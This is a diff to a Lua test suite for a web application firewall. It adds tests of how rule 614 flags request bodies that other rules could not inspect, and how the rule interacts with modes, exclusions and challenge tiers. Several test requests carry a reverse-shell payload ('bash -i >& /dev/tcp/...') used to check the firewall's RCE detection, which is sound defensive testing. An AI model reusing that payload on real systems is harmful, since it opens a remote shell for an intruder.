@@ -41,7 +41,7 @@ do
     assert(sources[id] == "native", id .. " ships at native")
     sources[id], ships = "shadow", ships + 1
   end
-  assert(ships == 137, ships)
+  assert(ships == 138, ships)
 end
 
 local SET = "0123456789ab"
@@ -637,6 +637,113 @@ do
     cfg.native_source[id] = from
   end
   cfg.native_source[427], cfg.native_source[428] = was[1], was[2]
+end
+
+-- ── Rule 614: a rule that acts could not be asked about the body ─────────────
+do
+  local shipped = require("cfm_waf_modes")
+  check(shipped[614].mode == "challenge_v2" and shipped[614].hold, "614 ships at challenge_v2, a ban held")
+  local was, minute = {}, 900
+  local function from(id, src) was[id] = was[id] or cfg.native_source[id]; cfg.native_source[id] = src end
+  for _, id in ipairs({ 614, 402, 426, 434, 335, 10001 }) do from(id, "native") end
+  local function ask(line, more)
+    local c = { uri = "/x", raw_uri = "/x", args = "", method = "POST", host = "t.example", ip = "192.0.2.1", cookie = "",
+      body = "a=1", headers = { ["content-type"] = "application/x-www-form-urlencoded", ["content-length"] = "3" } }
+    for k, v in pairs(more or {}) do c[k] = v end
+    minute = minute + 1
+    ngx.now = function() return minute * 300 end
+    ngx.var.cfm_waf_hits = "v=1 set=" .. SET .. " done=1" .. line
+    local _, reason, _, action, hits = waf.check(c)
+    local out = {}
+    for _, h in ipairs(hits or {}) do out[#out + 1] = h.waf_rule_id .. " " .. h.reason .. " " .. h.action end
+    return table.concat(out, "; "), action, reason
+  end
+  local function on(modes)
+    modes.rule_unanswered = modes.rule_unanswered or "challenge_v2"
+    modes.rule_body_facts_glued = modes.rule_body_facts_glued or "block" -- off, it takes BODY with it
+    set_only(modes)
+  end
+  local function body_of(ids, n) return " nr=" .. ids:gsub("%.", ",") .. " 614:BODY;t=rules;k=" .. ids .. ";o=" .. n .. ";past=0" end
+  local BODY = body_of("402.434", 2)
+  local SAID = "614 WAF_UNREAD:BODY challenge_v2"
+  on({ rule_upload_content = "block" })
+  local n = #logged
+  check(ask(BODY) == SAID, "614: " .. ask(BODY))
+  local seen
+  for i = n + 1, #logged do if logged[i]:find("evidence rule=614", 1, true) then seen = logged[i] end end
+  check(seen and seen:find("tag=BODY rules=402,434", 1, true), "614's evidence: " .. tostring(seen))
+  check(ask(" nr=402") == "" and ask("") == "", "not for the sender's doing, or nothing")
+  check(ask(" nr=402,434 614:BODY;t=rules;k=434;o=1;past=0") == "", "402 for what is ours, and 434 is off")
+  check(ask(" nr=402,434 614:BODY;t=rules;k=434;o=2;past=0") == SAID, "more rules than are named: any that was not reported")
+  check(ask(BODY, { body = "" }) == "", "no body read: its line is not this check's")
+  -- the rules that were not asked do nothing here
+  on({ rule_upload_content = "logonly" })
+  check(ask(BODY) == "", "the rules log only on this node")
+  on({ rule_php_superglobal_callable = "challenge_v2" })
+  check(ask(BODY) == SAID, "one of the two acts")
+  on({ rule_upload_content = "block" })
+  check(ask(BODY, { skip_rule_ids = { [402] = true } }) == "", "the one that acts is excluded")
+  check(ask(BODY, { skip_rule_ids = { [434] = true } }) == SAID, "the other one is")
+  n = #logged
+  check(ask(BODY, { skip_rule_ids = { [614] = true } }) == "", "614 itself is")
+  -- the site's owner switched the WAF off: the rules that stay on count, and no other
+  check(ask(BODY, { critical_only = true }) == "", "critical_only")
+  for i = n + 1, #logged do check(not logged[i]:find("evidence rule=614", 1, true), "evidence of no hit: " .. logged[i]) end
+  on({ rule_upload_content = "block" })
+  waf.set_rule(shipped[10001].name, "block")
+  check(ask(body_of("402.10001", 2), { critical_only = true }) == SAID, "critical_only, a CVE's rule")
+  on({ rule_upload_content = "block" })
+  -- a body that the vhost, or the node, takes as it is
+  check(ask(BODY, { skip_rule_ids = { [420] = true } }) == "", "420 is excluded")
+  check(ask(BODY:gsub("BODY", "BUDGET"), { skip_rule_ids = { [420] = true } }) == "614 WAF_UNREAD:BUDGET challenge_v2", "and says nothing of the budget")
+  on({ rule_upload_content = "block", rule_body_facts_glued = "disabled" })
+  check(ask(BODY) == "", "420 is off on this node")
+  on({ rule_upload_content = "block" })
+  -- a plugin's upload: 402 stands down there
+  local INSTALL = { uri = "/wp-admin/update.php", raw_uri = "/wp-admin/update.php?action=upload-plugin", args = "action=upload-plugin" }
+  check(ask(BODY, INSTALL) == "", "402 stands down on an installer")
+  on({ rule_php_file_body = "block" })
+  from(416, "native")
+  check(ask(body_of("402.416", 2), INSTALL) == SAID, "416 does not")
+  -- the Lua's own answer
+  on({ rule_upload_content = "block" })
+  from(402, "lua")
+  check(ask(BODY) == "", "the Lua decides 402 here")
+  from(402, "native")
+  -- a rule that ships at logonly and blocks on this node
+  on({ rule_upload_content_whole = "block" })
+  check(ask(body_of("426", 1)) == SAID, "426 blocks on this node")
+  on({ rule_upload_content = "block" })
+  -- a rule at logonly with a tag that blocks
+  on({ rule_probe_marker = cfg.rule_probe_marker })
+  waf.set_rule("rule_probe_marker", shipped[335].mode)
+  check(ask(body_of("335", 1)) == SAID, "a tag of it blocks")
+  -- its own switches
+  on({ rule_upload_content = "block", rule_unanswered = "disabled" })
+  check(ask(BODY) == "", "disabled")
+  on({ rule_upload_content = "block", rule_unanswered = "logonly" })
+  check(ask(BODY) == "614 WAF_UNREAD:BODY logonly", "logonly")
+  on({ rule_upload_content = "block", rule_unanswered = "block" })
+  local out, action = ask(BODY)
+  check(out == "614 WAF_UNREAD:BODY block" and action == "block", "at block it blocks: " .. out)
+  on({ rule_upload_content = "block" })
+  cfg.native_source[614] = "lua"
+  check(ask(BODY) == "", "switched off by its source")
+  cfg.native_source[614] = "native"
+  -- behind any other hit, a challenge of a high-risk family first of all: a cleared client is
+  -- judged by the headline, and 614's says little
+  on({ rule_upload_content = "block", rule_webshell_ping = "challenge_v2", rule_reverse_shell = "challenge_v2" })
+  local all, act, reason = ask(BODY, { args = "a=bash -i >& /dev/tcp/1.2.3.4/1" })
+  check(all:find("614 ", 1, true) and act == "challenge_v2" and reason:find("^WAF_RCE"), "the headline: " .. tostring(reason) .. " of " .. all)
+  -- a node may have set that one to a lesser tier
+  on({ rule_upload_content = "block", rule_reverse_shell = "challenge", rule_unanswered = "challenge_click" })
+  all, act, reason = ask(BODY, { args = "a=bash -i >& /dev/tcp/1.2.3.4/1" })
+  check(all:find("614 ", 1, true) and act == "challenge" and reason:find("^WAF_RCE"), "still its headline: " .. tostring(reason) .. " of " .. all)
+  on({ rule_upload_content = "block", rule_reverse_shell = "challenge", rule_unanswered = "block" })
+  all, act, reason = ask(BODY, { args = "a=bash -i >& /dev/tcp/1.2.3.4/1" })
+  check(act == "block" and reason == "WAF_UNREAD:BODY", "a block is a block: " .. tostring(reason))
+  check(waf.post_clearance_action("challenge_v2", "WAF_UNREAD:BODY", "logonly", "block") == "logonly", "once the challenge is solved it is logged")
+  for id, src in pairs(was) do cfg.native_source[id] = src end
 end
 
 -- ── Rule 426: an uploaded file read whole ────────────────────────────────────
